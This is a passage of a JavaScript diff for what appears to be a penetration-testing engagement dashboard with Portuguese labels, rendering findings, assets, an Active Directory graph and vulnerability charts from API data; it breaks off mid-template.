+async function onEngagementChange() {
+  EID = document.getElementById('eng-sel').value;
+  if (!EID) return;
+  await Promise.all([loadDashboard(), loadAssets(), loadVulns(), loadExploit(), loadAD(), loadPurple()]);
+}
+
+// ═══════════════ DASHBOARD ═══════════════
+async function loadDashboard() {
+  const stats = await api(`/stats/extended`);
+  const findings = await api(`/engagements/${EID}/findings`);
+  FINDINGS = Array.isArray(findings) ? findings : [];
+  const tasks = await api(`/engagements/${EID}/tasks`);
+  TASKS = Array.isArray(tasks) ? tasks : [];
+  renderDashMetrics(stats);
+  renderRiskGauge(stats);
+  renderSevDonut();
+  renderKillchain('killchain');
+  renderMitre();
+  renderTopFindings();
+  renderTimeline();
+}
+
+function renderDashMetrics(s) {
+  if (!s) s = {};
+  const c = countSev();
+  const m = [
+    {v: HOSTS.length || s.total_hosts || '—', l:'Hosts', sub:'ativos na rede', color:'var(--blue)'},
+    {v: SERVICES.length || s.total_services || '—', l:'Serviços', sub:'portas abertas', color:'var(--cyan)'},
+    {v: FINDINGS.length || s.total_findings || 0, l:'Achados', sub:`${c.critical} críticos`, color:'var(--ltred)'},
+    {v: TASKS.length || s.total_tasks || 0, l:'Tarefas', sub:`${s.tasks_completed||0} concluídas`, color:'var(--green)'},
+  ];
+  document.getElementById('dash-metrics').innerHTML = m.map(x => `
+    <div class="metric"><div class="bar" style="background:${x.color}"></div>
+    <div class="val" style="color:${x.color}">${x.v}</div>
+    <div class="lbl">${x.l}</div><div class="sub">${x.sub}</div></div>`).join('');
+}
+
+function countSev() {
+  const c = {critical:0,high:0,medium:0,low:0,info:0};
+  FINDINGS.forEach(f => { const s = (f.severity||'').toLowerCase(); if(c[s]!==undefined) c[s]++; });
+  return c;
+}
+
+function renderRiskGauge(s) {
+  const score = s?.risk_score ?? Math.min(100, FINDINGS.length * 8 + countSev().critical * 20);
+  const clamped = Math.min(100, Math.max(0, score));
+  const angle = (clamped / 100) * 180;
+  const color = clamped >= 75 ? 'var(--ltred)' : clamped >= 50 ? 'var(--orange)' : clamped >= 25 ? 'var(--yellow)' : 'var(--green)';
+  const rad = (a) => (a - 180) * Math.PI / 180;
+  const ex = 90 + 80 * Math.cos(rad(angle));
+  const ey = 95 + 80 * Math.sin(rad(angle));
+  const large = angle > 180 ? 1 : 0;
+  document.getElementById('risk-gauge').innerHTML = `
+    <svg viewBox="0 0 200 120">
+      <path d="M 20 95 A 80 80 0 0 1 180 95" fill="none" stroke="rgba(255,255,255,.08)" stroke-width="12" stroke-linecap="round"/>
+      <path d="M 20 95 A 80 80 0 ${large} 1 ${ex.toFixed(1)} ${ey.toFixed(1)}" fill="none" stroke="${color}" stroke-width="12" stroke-linecap="round"/>
+      <text x="100" y="88" text-anchor="middle" fill="${color}" font-size="36" font-weight="900">${clamped}</text>
+      <text x="100" y="108" text-anchor="middle" fill="#64748b" font-size="11">RISCO</text>
+    </svg>`;
+}
+
+function renderSevDonut() {
+  const c = countSev();
+  const data = [
+    {v:c.critical,l:'Crítico',c:'#ef4444'}, {v:c.high,l:'Alto',c:'#f97316'},
+    {v:c.medium,l:'Médio',c:'#eab308'}, {v:c.low,l:'Baixo',c:'#3b82f6'}, {v:c.info,l:'Info',c:'#6b7280'}
+  ].filter(d => d.v > 0);
+  const total = data.reduce((s,d) => s + d.v, 0) || 1;
+  let paths = '', cum = 0;
+  data.forEach(d => {
+    const pct = d.v / total;
+    const start = cum * 360 - 90;
+    cum += pct;
+    const end = cum * 360 - 90;
+    const sr = start * Math.PI / 180, er = end * Math.PI / 180;
+    const r = 70, cx = 90, cy = 90;
+    const x1 = cx + r * Math.cos(sr), y1 = cy + r * Math.sin(sr);
+    const x2 = cx + r * Math.cos(er), y2 = cy + r * Math.sin(er);
+    const large = pct > 0.5 ? 1 : 0;
+    paths += `<path d="M${cx},${cy} L${x1},${y1} A${r},${r} 0 ${large},1 ${x2},${y2} Z" fill="${d.c}" opacity="0.85"/>`;
+  });
+  const legend = data.map(d => `<span class="item"><span class="dot" style="background:${d.c}"></span>${d.l}: ${d.v}</span>`).join('');
+  document.getElementById('sev-donut').innerHTML = `
+    <svg viewBox="0 0 180 180">${paths}<circle cx="90" cy="90" r="40" fill="var(--bg2)"/>
+    <text x="90" y="86" text-anchor="middle" fill="var(--tx0)" font-size="22" font-weight="800">${total}</text>
+    <text x="90" y="100" text-anchor="middle" fill="var(--tx2)" font-size="9">TOTAL</text></svg>
+    <div class="donut-legend">${legend}</div>`;
+}
+
+function renderKillchain(id) {
+  const phases = ['Recon','Weaponize','Deliver','Exploit','Install','C2','Actions'];
+  const reached = Math.min(phases.length, Math.max(1, Math.ceil(FINDINGS.length / 3)));
+  document.getElementById(id).innerHTML = phases.map((p,i) =>
+    `<div class="kc-step ${i < reached-1 ? 'reached' : ''} ${i === reached-1 ? 'active' : ''}">${p}</div>`
+  ).join('');
+}
+
+function renderMitre() {
+  const tactics = ['Initial Access','Execution','Persistence','Priv Esc','Defense Evasion',
+    'Credential Access','Discovery','Lateral Movement','Collection','Exfiltration','Impact'];
+  const counts = {};
+  tactics.forEach(t => counts[t] = 0);
+  FINDINGS.forEach(f => {
+    const mt = f.mitre_tactic || f.mitre_technique || '';
+    tactics.forEach(t => { if (mt.toLowerCase().includes(t.toLowerCase().split(' ')[0].toLowerCase())) counts[t]++; });
+  });
+  let html = '<table><tr>';
+  tactics.forEach(t => html += `<th>${t.replace(' ','<br>')}</th>`);
+  html += '</tr><tr>';
+  tactics.forEach(t => {
+    const v = counts[t];
+    const bg = v === 0 ? 'transparent' : v <= 2 ? 'rgba(234,179,8,.2)' : v <= 5 ? 'rgba(249,115,22,.3)' : 'rgba(239,68,68,.4)';
+    const fg = v === 0 ? 'var(--tx2)' : 'var(--tx0)';
+    html += `<td style="background:${bg};color:${fg}">${v||'—'}</td>`;
+  });
+  html += '</tr></table>';
+  document.getElementById('mitre-heatmap').innerHTML = html;
+}
+
+function renderTopFindings() {
+  const top = [...FINDINGS].sort((a,b) => (b.cvss||0)-(a.cvss||0)).slice(0,5);
+  if (!top.length) { document.getElementById('top-findings').innerHTML = '<div class="empty-state"><p>Sem achados ainda</p></div>'; return; }
+  document.getElementById('top-findings').innerHTML = top.map((f,i) => `
+    <div style="display:flex;gap:10px;align-items:center;padding:8px 0;border-bottom:1px solid rgba(255,255,255,.04)">
+      <span style="font-size:18px;font-weight:800;color:var(--tx2);min-width:24px">${i+1}</span>
+      <span class="sev-badge sev-${(f.severity||'info').toLowerCase()}">${f.severity||'?'}</span>
+      <span style="flex:1;font-size:12px">${esc(f.title)}</span>
+      <span class="mono" style="font-size:11px;color:var(--tx2)">${f.target||''}</span>
+      <span style="font-weight:700;font-size:13px;color:var(--orange)">${f.cvss||'—'}</span>
+    </div>`).join('');
+}
+
+function renderTimeline() {
+  const items = TASKS.slice(-10).reverse();
+  if (!items.length) { document.getElementById('timeline').innerHTML = '<div class="empty-state"><p>Sem atividade recente</p></div>'; return; }
+  document.getElementById('timeline').innerHTML = items.map(t => {
+    const color = t.exit_code === 0 ? 'var(--green)' : t.exit_code ? 'var(--ltred)' : 'var(--yellow)';
+    const time = (t.completed_at || t.created_at || '').split('T').pop()?.substring(0,8) || '';
+    return `<div class="timeline-item">
+      <span class="time">${time}</span><span class="dot" style="background:${color}"></span>
+      <span class="text"><strong>${esc(t.tool)}</strong> → ${esc(t.target)} ${t.exit_code===0?'✓':t.exit_code?'✗':'⏳'}</span>
+    </div>`;
+  }).join('');
+}
+
+// ═══════════════ ASSETS ═══════════════
+async function loadAssets() {
+  const hosts = await api(`/engagements/${EID}/host-info`);
+  const services = await api(`/engagements/${EID}/services`);
+  HOSTS = Array.isArray(hosts) ? hosts : [];
+  SERVICES = Array.isArray(services) ? services : [];
+  if (!HOSTS.length && FINDINGS.length) {
+    const seen = new Set();
+    FINDINGS.forEach(f => { if (f.target && !seen.has(f.target)) { seen.add(f.target); HOSTS.push({ip:f.target,hostname:'',os:'',fqdn:'',netbios:'',domain:''}); }});
+  }
+  renderAssets();
+}
+
+function renderAssets() {
+  document.getElementById('asset-count').textContent = `(${HOSTS.length})`;
+  const m = [
+    {v:HOSTS.length,l:'Hosts',color:'var(--blue)'},
+    {v:SERVICES.length||'—',l:'Serviços',color:'var(--cyan)'},
+    {v:new Set(SERVICES.map(s=>s.port)).size||'—',l:'Portas Únicas',color:'var(--green)'},
+    {v:new Set(HOSTS.map(h=>h.os).filter(Boolean)).size||'—',l:'SOs Distintos',color:'var(--purple)'},
+  ];
+  document.getElementById('asset-metrics').innerHTML = m.map(x => `
+    <div class="metric"><div class="bar" style="background:${x.color}"></div>
+    <div class="val" style="color:${x.color}">${x.v}</div><div class="lbl">${x.l}</div></div>`).join('');
+
+  const tbody = document.getElementById('asset-table');
+  if (!HOSTS.length) { tbody.innerHTML = '<tr><td colspan="7"><div class="empty-state"><p>Sem dados de hosts</p></div></td></tr>'; return; }
+  tbody.innerHTML = HOSTS.map((h,i) => {
+    const svcs = SERVICES.filter(s => s.host === h.ip || s.ip === h.ip);
+    const ports = svcs.map(s => s.port).join(', ') || '—';
+    const riskLevel = svcs.length > 10 ? 'critical' : svcs.length > 5 ? 'high' : svcs.length > 2 ? 'medium' : 'low';
+    const svcDetail = svcs.map(s => `<tr style="font-size:11px;color:var(--tx1)"><td style="padding:3px 10px">${s.port||''}</td><td style="padding:3px 10px">${s.protocol||'tcp'}</td><td style="padding:3px 10px">${esc(s.service||s.version||'')}</td><td style="padding:3px 10px;max-width:300px;overflow:hidden;text-overflow:ellipsis">${esc(s.banner||'')}</td></tr>`).join('');
+    return `
+    <tr class="asset-row" data-risk="${riskLevel}" onclick="toggleAssetDetail(${i})" style="cursor:pointer">
+      <td style="color:var(--tx2)">▸</td>
+      <td class="mono">${esc(h.ip)}</td><td>${esc(h.hostname||h.fqdn||'—')}</td>
+      <td>${esc(h.os||'—')}</td><td>${svcs.length}</td><td class="mono" style="font-size:11px">${ports}</td>
+      <td><span class="sev-badge sev-${riskLevel}">${riskLevel}</span></td>
+    </tr>
+    <tr class="asset-detail" id="asset-detail-${i}" style="display:none">
+      <td colspan="7" style="padding:0 10px 10px 40px;background:var(--bg1)">
+        <table style="margin-top:4px"><thead><tr><th>Porta</th><th>Protocolo</th><th>Serviço</th><th>Banner</th></tr></thead><tbody>${svcDetail||'<tr><td colspan="4" style="color:var(--tx2)">Sem dados de serviço</td></tr>'}</tbody></table>
+      </td>
+    </tr>`;
+  }).join('');
+  renderNetworkMap();
+}
+
+function toggleAssetDetail(i) {
+  const el = document.getElementById('asset-detail-' + i);
+  el.style.display = el.style.display === 'none' ? '' : 'none';
+}
+
+function renderNetworkMap() {
+  const container = document.getElementById('network-map');
+  if (!HOSTS.length) { container.innerHTML = '<div class="empty-state" style="padding-top:120px"><p>Sem dados de rede</p></div>'; return; }
+  const w = container.clientWidth || 800, h = 350;
+  const nodes = HOSTS.slice(0, 50).map((host, i) => {
+    const angle = (i / Math.min(HOSTS.length, 50)) * Math.PI * 2;
+    const r = Math.min(w, h) * 0.35;
+    return { x: w/2 + r * Math.cos(angle), y: h/2 + r * Math.sin(angle), ip: host.ip, hostname: host.hostname };
+  });
+  let svg = `<svg viewBox="0 0 ${w} ${h}" xmlns="http://www.w3.org/2000/svg">`;
+  nodes.forEach(n => {
+    svg += `<line x1="${w/2}" y1="${h/2}" x2="${n.x}" y2="${n.y}" stroke="rgba(255,255,255,.06)" stroke-width="1"/>`;
+  });
+  svg += `<circle cx="${w/2}" cy="${h/2}" r="8" fill="var(--red)" opacity="0.8"/>`;
+  svg += `<text x="${w/2}" y="${h/2+22}" text-anchor="middle" fill="var(--tx2)" font-size="9">Gateway</text>`;
+  nodes.forEach(n => {
+    svg += `<circle cx="${n.x}" cy="${n.y}" r="5" fill="var(--blue)" opacity="0.7"/>`;
+    svg += `<text x="${n.x}" y="${n.y-10}" text-anchor="middle" fill="var(--tx2)" font-size="8">${n.ip.split('.').pop()}</text>`;
+  });
+  svg += '</svg>';
+  container.innerHTML = svg;
+}
+
+// Asset filter
+document.getElementById('asset-filters')?.addEventListener('click', (e) => {
+  if (!e.target.classList.contains('filter-btn')) return;
+  document.querySelectorAll('#asset-filters .filter-btn').forEach(b => b.classList.remove('active'));
+  e.target.classList.add('active');
+  const f = e.target.dataset.filter;
+  document.querySelectorAll('.asset-row').forEach(row => {
+    row.style.display = (f === 'all' || row.dataset.risk === f) ? '' : 'none';
+    const idx = row.querySelector('td')?.parentElement.id?.replace('asset-detail-','');
+  });
+});
+
+// ═══════════════ ACTIVE DIRECTORY ═══════════════
+async function loadAD() {
+  const adObjs = await api(`/engagements/${EID}/ad-objects`);
+  const adStats = await api(`/engagements/${EID}/ad-stats`);
+  AD_DATA = { objects: adObjs || [], stats: adStats || {} };
+  renderADView();
+}
+
+function renderADView() {
+  const s = AD_DATA.stats || {};
+  document.getElementById('ad-domain-info').innerHTML = `
+    <div style="display:grid;gap:6px;font-size:12px">
+      <div><strong style="color:var(--tx2)">Domínio:</strong> <span class="mono">${esc(s.domain_name||'N/A')}</span></div>
+      <div><strong style="color:var(--tx2)">Nível Funcional:</strong> ${esc(s.functional_level||'N/A')}</div>
+      <div><strong style="color:var(--tx2)">Domain Controllers:</strong> ${s.dc_count||'N/A'}</div>
+      <div><strong style="color:var(--tx2)">Trusts:</strong> ${s.trust_count||'N/A'}</div>
+      <div><strong style="color:var(--tx2)">Forest:</strong> <span class="mono">${esc(s.forest_name||'N/A')}</span></div>
+    </div>`;
+
+  const stats = [
+    {v:s.total_users||'—',l:'Usuários',c:'var(--nUser)'},
+    {v:s.total_computers||'—',l:'Computadores',c:'var(--nComp)'},
+    {v:s.total_groups||'—',l:'Grupos',c:'var(--nGroup)'},
+    {v:s.privileged_accounts||'—',l:'Privilegiados',c:'var(--ltred)'},
+    {v:s.kerberoastable||'—',l:'Kerberoastable',c:'var(--orange)'},
+    {v:s.asreproastable||'—',l:'AS-REP Roast',c:'var(--yellow)'},
+    {v:s.paths_to_da||'—',l:'Paths → DA',c:'var(--ltred)'},
+    {v:s.unconstrained_deleg||'—',l:'Uncons. Deleg.',c:'var(--orange)'},
+  ];
+  document.getElementById('ad-stats-grid').innerHTML = stats.map(x =>
+    `<div class="ad-stat"><div class="val" style="color:${x.c}">${x.v}</div><div class="lbl">${x.l}</div></div>`
+  ).join('');
+
+  document.getElementById('ad-exec-metrics').innerHTML = `
+    <div style="font-size:12px;color:var(--tx1);display:grid;gap:8px">
+      <div>Caminhos até Domain Admin: <strong style="color:var(--ltred)">${s.paths_to_da||'N/A'}</strong></div>
+      <div>Comprimento médio do caminho: <strong>${s.avg_path_length||'N/A'}</strong> hops</div>
+      <div>Principal de maior risco: <strong style="color:var(--orange)">${esc(s.highest_risk_principal||'N/A')}</strong></div>
+      <div>Contas com DCSync: <strong style="color:var(--ltred)">${s.dcsync_capable||'N/A'}</strong></div>
+    </div>`;
+
+  renderADGraph();
+}
+
+function renderADGraph() {
+  const svg = document.getElementById('ad-graph');
+  const container = document.getElementById('ad-graph-container');
+  const W = container.clientWidth || 600, H = 450;
+  svg.setAttribute('viewBox', `0 0 ${W} ${H}`);
+
+  const objects = AD_DATA.objects || [];
+  if (!objects.length) {
+    // Generate sample topology from HOSTS + FINDINGS when no AD data
+    const demoNodes = [];
+    const demoEdges = [];
+    if (HOSTS.length) {
+      demoNodes.push({id:'gw',name:'Gateway',type:'dc',object_type:'dc'});
+      HOSTS.forEach((h,i) => {
+        const type = (h.hostname||'').toLowerCase().includes('ad') || (h.fqdn||'').toLowerCase().includes('ad') ? 'dc' : 'computer';
+        demoNodes.push({id:'h'+i,name:h.hostname||h.ip,type:type,ip:h.ip,object_type:type});
+        demoEdges.push({source:'gw',target:'h'+i,type:'network'});
+      });
+      FINDINGS.forEach(f => {
+        const hIdx = HOSTS.findIndex(h => h.ip === f.target);
+        if (hIdx >= 0 && f.severity === 'critical') {
+          demoEdges.push({source:'h'+hIdx,target:'gw',type:'attack',label:f.title});
+        }
+      });
+      objects.push(...demoNodes);
+      AD_DATA.stats = AD_DATA.stats || {};
+      AD_DATA.stats.edges = demoEdges;
+    } else {
+      svg.innerHTML = `<text x="${W/2}" y="${H/2}" text-anchor="middle" fill="var(--tx2)" font-size="14">Sem dados de topologia</text>`;
+      return;
+    }
+  }
+
+  const iconMap = {
+    user: {shape:'circle', color:'#3b82f6', r:8, icon:'👤'},
+    computer: {shape:'rect', color:'#10b981', r:8, icon:'🖥️'},
+    group: {shape:'diamond', color:'#f59e0b', r:9, icon:'👥'},
+    dc: {shape:'hexagon', color:'#ef4444', r:12, icon:'🏰'},
+    ou: {shape:'circle', color:'#8b5cf6', r:6, icon:'📁'},
+    gpo: {shape:'rect', color:'#06b6d4', r:7, icon:'📋'},
+  };
+  const nodes = objects.filter(o => o.type || o.object_type).slice(0, 100).map((o, i) => {
+    const type = o.type || o.object_type || 'computer';
+    const cfg = iconMap[type] || iconMap.computer;
+    return {
+      ...o, id: o.id || o.name || i, type: type,
+      x: W/2 + (Math.random()-.5) * W * 0.75,
+      y: H/2 + (Math.random()-.5) * H * 0.75,
+      vx: 0, vy: 0,
+      r: cfg.r, color: cfg.color, shape: cfg.shape
+    };
+  });
+  const edges = (AD_DATA.stats?.edges || []).slice(0, 300);
+  const nodeMap = {};
+  nodes.forEach(n => nodeMap[n.id] = n);
+
+  // Force-directed layout
+  const gravity = 0.0015, repulsion = 1200, springLen = 100, springK = 0.015, damping = 0.75;
+  for (let iter = 0; iter < 80; iter++) {
+    nodes.forEach(a => {
+      nodes.forEach(b => {
+        if (a === b) return;
+        let dx = a.x - b.x, dy = a.y - b.y;
+        let d = Math.max(1, Math.sqrt(dx*dx + dy*dy));
+        let f = repulsion / (d * d);
+        a.vx += dx/d * f; a.vy += dy/d * f;
+      });
+    });
+    edges.forEach(e => {
+      const s = nodeMap[e.source], t = nodeMap[e.target];
+      if (!s || !t) return;
+      let dx = t.x - s.x, dy = t.y - s.y;
+      let d = Math.max(1, Math.sqrt(dx*dx + dy*dy));
+      let f = (d - springLen) * springK;
+      s.vx += dx/d * f; s.vy += dy/d * f;
+      t.vx -= dx/d * f; t.vy -= dy/d * f;
+    });
+    nodes.forEach(n => {
+      n.vx += (W/2 - n.x) * gravity;
+      n.vy += (H/2 - n.y) * gravity;
+      n.x += n.vx * 0.3; n.y += n.vy * 0.3;
+      n.vx *= damping; n.vy *= damping;
+      n.x = Math.max(30, Math.min(W-30, n.x));
+      n.y = Math.max(30, Math.min(H-30, n.y));
+    });
+  }
+
+  // Render SVG
+  let svgContent = `<defs>
+    <marker id="arr" markerWidth="10" markerHeight="7" refX="10" refY="3.5" orient="auto">
+      <polygon points="0 0, 10 3.5, 0 7" fill="rgba(255,255,255,.15)"/></marker>
+    <marker id="arr-atk" markerWidth="10" markerHeight="7" refX="10" refY="3.5" orient="auto">
+      <polygon points="0 0, 10 3.5, 0 7" fill="#ef4444"/></marker>
+    <filter id="glow"><feGaussianBlur stdDeviation="3" result="g"/>
+      <feMerge><feMergeNode in="g"/><feMergeNode in="SourceGraphic"/></feMerge></filter>
+    <radialGradient id="bg-grad" cx="50%" cy="50%" r="50%">
+      <stop offset="0%" style="stop-color:rgba(30,41,59,.4)"/>
+      <stop offset="100%" style="stop-color:transparent"/></radialGradient>
+  </defs>
+  <rect width="${W}" height="${H}" fill="url(#bg-grad)" rx="8"/>`;
+
+  // Grid
+  for (let gx = 50; gx < W; gx += 50)
+    svgContent += `<line x1="${gx}" y1="0" x2="${gx}" y2="${H}" stroke="rgba(255,255,255,.02)"/>`;
+  for (let gy = 50; gy < H; gy += 50)
+    svgContent += `<line x1="0" y1="${gy}" x2="${W}" y2="${gy}" stroke="rgba(255,255,255,.02)"/>`;
+
+  // Edges
+  edges.forEach(e => {
+    const s = nodeMap[e.source], t = nodeMap[e.target];
+    if (!s || !t) return;
+    const isAttack = e.type === 'attack' || e.is_attack;
+    const stroke = isAttack ? '#ef4444' : 'rgba(255,255,255,.08)';
+    const sw = isAttack ? 2.5 : 1;
+    const dash = isAttack ? 'stroke-dasharray="6,3"' : '';
+    const marker = isAttack ? 'arr-atk' : 'arr';
+    const filter = isAttack ? 'filter="url(#glow)"' : '';
+    // Curved edge
+    const mx = (s.x + t.x) / 2 + (Math.random()-.5) * 20;
+    const my = (s.y + t.y) / 2 + (Math.random()-.5) * 20;
+    svgContent += `<path d="M${s.x},${s.y} Q${mx},${my} ${t.x},${t.y}" fill="none" stroke="${stroke}" stroke-width="${sw}" ${dash} marker-end="url(#${marker})" ${filter} opacity="${isAttack?1:.6}"/>`;
+    if (isAttack && e.label) {
+      svgContent += `<text x="${mx}" y="${my-6}" text-anchor="middle" fill="#ef4444" font-size="7" opacity="0.8">${esc((e.label||'').substring(0,25))}</text>`;
+    }
+  });
+
+  // Nodes
+  nodes.forEach(n => {
+    const halo = edges.some(e => (e.source===n.id || e.target===n.id) && (e.type==='attack' || e.is_attack));
+    if (halo) {
+      svgContent += `<circle cx="${n.x}" cy="${n.y}" r="${n.r+6}" fill="none" stroke="#ef4444" stroke-width="1" opacity="0.3" stroke-dasharray="3,2"/>`;
+    }
+    if (n.shape === 'rect') {
+      svgContent += `<rect x="${n.x-n.r}" y="${n.y-n.r}" width="${n.r*2}" height="${n.r*2}" rx="3" fill="${n.color}" opacity="0.85" style="cursor:pointer"><title>${esc(n.name||n.id)} (${n.type})${n.ip?' — '+n.ip:''}</title></rect>`;
+    } else if (n.shape === 'diamond') {
+      svgContent += `<polygon points="${n.x},${n.y-n.r} ${n.x+n.r},${n.y} ${n.x},${n.y+n.r} ${n.x-n.r},${n.y}" fill="${n.color}" opacity="0.85" style="cursor:pointer"><title>${esc(n.name||n.id)} (${n.type})</title></polygon>`;
+    } else if (n.shape === 'hexagon') {
+      const r = n.r;
+      const pts = Array.from({length:6}, (_,i) => {
+        const a = Math.PI/6 + i*Math.PI/3;
+        return `${n.x+r*Math.cos(a)},${n.y+r*Math.sin(a)}`;
+      }).join(' ');
+      svgContent += `<polygon points="${pts}" fill="${n.color}" opacity="0.85" style="cursor:pointer"><title>${esc(n.name||n.id)} (${n.type})</title></polygon>`;
+    } else {
+      svgContent += `<circle cx="${n.x}" cy="${n.y}" r="${n.r}" fill="${n.color}" opacity="0.85" style="cursor:pointer"><title>${esc(n.name||n.id)} (${n.type})${n.ip?' — '+n.ip:''}</title></circle>`;
+    }
+    svgContent += `<text x="${n.x}" y="${n.y - n.r - 4}" text-anchor="middle" fill="var(--tx2)" font-size="8" font-weight="500">${esc((n.name||'').substring(0,18))}</text>`;
+  });
+
+  // Attack path count badge
+  const atkCount = edges.filter(e => e.type==='attack' || e.is_attack).length;
+  if (atkCount > 0) {
+    svgContent += `<rect x="${W-120}" y="10" width="110" height="26" rx="6" fill="rgba(239,68,68,.15)" stroke="#ef4444" stroke-width="1"/>`;
+    svgContent += `<text x="${W-65}" y="27" text-anchor="middle" fill="#ef4444" font-size="11" font-weight="700">⚡ ${atkCount} Attack Path${atkCount>1?'s':''}</text>`;
+  }
+  svg.innerHTML = svgContent;
+}
+
+function findPath() {
+  const src = document.getElementById('pf-src').value;
+  const dst = document.getElementById('pf-dst').value;
+  if (!src || !dst) return;
+  document.getElementById('pf-result').innerHTML = `
+    <div style="margin-top:8px;padding:10px;background:var(--bg0);border-radius:var(--radius);font-size:12px;color:var(--tx1)">
+      <strong style="color:var(--red)">Caminho:</strong> ${esc(src)} → ... → ${esc(dst)}<br>
+      <span style="color:var(--tx2)">Busca de caminho requer dados BloodHound importados. Use o endpoint /api/engagements/${EID}/ad/path?source=${encodeURIComponent(src)}&target=${encodeURIComponent(dst)}</span>
+    </div>`;
+}
+
+// ═══════════════ VULNERABILITIES ═══════════════
+async function loadVulns() {
+  if (!FINDINGS.length) {
+    const f = await api(`/engagements/${EID}/findings`);
+    FINDINGS = Array.isArray(f) ? f : [];
+  }
+  renderVulns();
+}
+
+function renderVulns() {
+  const c = countSev();
+  document.getElementById('vuln-count').textContent = `(${FINDINGS.length})`;
+  const m = [
+    {v:c.critical,l:'Críticos',color:'var(--ltred)'}, {v:c.high,l:'Altos',color:'var(--orange)'},
+    {v:c.medium,l:'Médios',color:'var(--yellow)'}, {v:c.low+c.info,l:'Baixos/Info',color:'var(--blue)'},
+  ];
+  document.getElementById('vuln-metrics').innerHTML = m.map(x => `
+    <div class="metric"><div class="bar" style="background:${x.color}"></div>
+    <div class="val" style="color:${x.color}">${x.v}</div><div class="lbl">${x.l}</div></div>`).join('');
+
+  renderCVSSHistogram();
+  renderVulnHostMatrix();
+
+  const tbody = document.getElementById('vuln-table');
+  if (!FINDINGS.length) { tbody.innerHTML = '<tr><td colspan="8"><div class="empty-state"><p>Sem achados</p></div></td></tr>'; return; }
+  tbody.innerHTML = FINDINGS.map((f,i) => `
+    <tr onclick="showVulnDetail(${i})" style="cursor:pointer">
+      <td class="mono" style="font-size:11px">${f.id?('VULN-'+String(f.id).padStart(3,'0')):'—'}</td>
+      <td>${esc(f.title)}</td>
+      <td><span class="sev-badge sev-${(f.severity||'info').toLowerCase()}">${f.severity||'?'}</span></td>
+      <td style="font-weight:700">${f.cvss||'—'}</td>
+      <td class="mono" style="font-size:11px">${esc(f.target||'')}</td>
+      <td class="mono" style="font-size:11px">${esc(f.cve||'—')}</td>
+      <td><span class="tag">${esc(f.mitre_technique||f.tool_used||'—')}</span></td>
+      <td>${f.validated ? '<span class="pill pill-green">Validado</span>' : '<span class="pill pill-yellow">Pendente</span>'}</td>
+    </tr>`).join('');
+}
+
+function renderCVSSHistogram() {
+  const bins = [0,0,0,0,0]; // 0-2, 2-4, 4-6, 6-8, 8-10
+  FINDINGS.forEach(f => {
+    const v = f.cvss || 0;
+    const idx = Math.min(4, Math.floor(v / 2));
+    bins[idx]++;
+  });
+  const max = Math.max(...bins, 1);
+  const labels = ['0-2','2-4','4-6','6-8','8-10'];
+  const colors = ['var(--muted)','var(--blue)','var(--yellow)','var(--orange)','var(--ltred)'];
+  const w = 100 / labels.length;
+  let svg = `<svg viewBox="0 0 300 160" preserveAspectRatio="none" style="width:100%;height:160px">`;
+  bins.forEach((b,i) => {
+    const h = (b/max) * 120;
+    svg += `<rect x="${i*60+10}" y="${140-h}" width="45" height="${h}" rx="3" fill="${colors[i]}" opacity="0.7"/>`;
+    svg += `<text x="${i*60+32}" y="${140-h-5}" text-anchor="middle" fill="var(--tx1)" font-size="10">${b}</text>`;
+    svg += `<text x="${i*60+32}" y="155" text-anchor="middle" fill="var(--tx2)" font-size="9">${labels[i]}</text>`;
+  });
+  svg += '</svg>';
+  document.getElementById('cvss-histogram').innerHTML = svg;
+}
+
+function renderVulnHostMatrix() {
+  const hostVulns = {};
+  FINDINGS.forEach(f => {
+    const h = f.target || 'unknown';
+    if (!hostVulns[h]) hostVulns[h] = {critical:0,high:0,medium:0,low:0};
+    const s = (f.severity||'').toLowerCase();
+    if (hostVulns[h][s] !== undefined) hostVulns[h][s]++;
+  });
+  const hosts = Object.entries(hostVulns).sort((a,b) => (b[1].critical+b[1].high) - (a[1].critical+a[1].high));
+  if (!hosts.length) { document.getElementById('vuln-host-matrix').innerHTML = '—'; return; }
+  let html = '<table><thead><tr><th>Host</th><th>C</th><th>H</th><th>M</th><th>L</th></tr></thead><tbody>';
+  hosts.forEach(([h, v]) => {
+    html += `<tr><td class="mono" style="font-size:11px">${esc(h)}</td>
+      <td style="color:var(--ltred);font-weight:700;text-align:center">${v.critical||''}</td>
+      <td style="color:var(--orange);font-weight:700;text-align:center">${v.high||''}</td>
+      <td style="color:var(--yellow);text-align:center">${v.medium||''}</td>
+      <td style="color:var(--blue);text-align:center">${v.low||''}</td></tr>`;
+  });
+  html += '</tbody></table>';
+  document.getElementById('vuln-host-matrix').innerHTML = html;
+}
+
+function showVulnDetail(i) {
+  const f = FINDINGS[i]; if (!f) return;
+  const panel = document.getElementById('vuln-detail');
+  panel.classList.add('open');
+  panel.innerHTML = `
+    <button class="close-btn" onclick="this.parentElement.classList.remove('open')">✕</button>
+    <div style="display:flex;align-items:center;gap:10px;margin-bottom:12px">
+      <span class="sev-badge sev-${(f.severity||'').toLowerCase()}" style="font-size:12px;padding:4px 14px">${f.severity}</span>
+      <span style="font-size:16px;font-weight:700">${esc(f.title)}</span>
+      <span style="font-weight:700;color:var(--orange);margin-left:auto">CVSS ${f.cvss||'—'}</span>
+    </div>
+    <div class="section-title">Detalhes</div>
+    <div style="font-size:12px;color:var(--tx1);line-height:1.6;margin-bottom:12px">
+      <strong>Host:</strong> <span class="mono">${esc(f.target||'')}</span><br>
+      <strong>CVE:</strong> ${esc(f.cve||'N/A')}<br>
+      <strong>Ferramenta:</strong> ${esc(f.tool_used||'N/A')}<br>
+      <strong>MITRE:</strong> ${esc(f.mitre_technique||'N/A')}
+    </div>
+    <div class="section-title">Descrição</div>
+    <div style="font-size:12px;color:var(--tx1);line-height:1.6">${esc(f.description||'')}</div>
+    <div class="section-title">Evidência</div>
+    <div class="terminal"><div class="header">Evidência de Exploração</div>
+      <div class="body">${esc(f.evidence||'Sem evidência registrada')}</div></div>
+    <div class="section-title">Recomendação</div>
+    <div style="font-size:12px;color:var(--tx1);line-height:1.6">${esc(f.recommendation||'—')}</div>
+    ${f.purple_team ? `
+    <div class="section-title">Análise Purple Team</div>
+    <div style="font-size:12px;color:var(--tx1);line-height:1.6">
+      <strong>Protocolo vulnerável:</strong> ${esc(f.purple_team.protocol||'')}<br>
+      <strong>Correção definitiva:</strong> ${esc(f.purple_team.correction||'')}<br>
+      <strong>Mitigação:</strong> ${esc(f.purple_team.mitigation||'')}<br>
+      <strong>Detecção:</strong> ${esc(f.purple_team.detection||'')}<br>
+      <strong>Tecnologia recomendada:</strong> ${esc(f.purple_team.recommended_tech||'')}
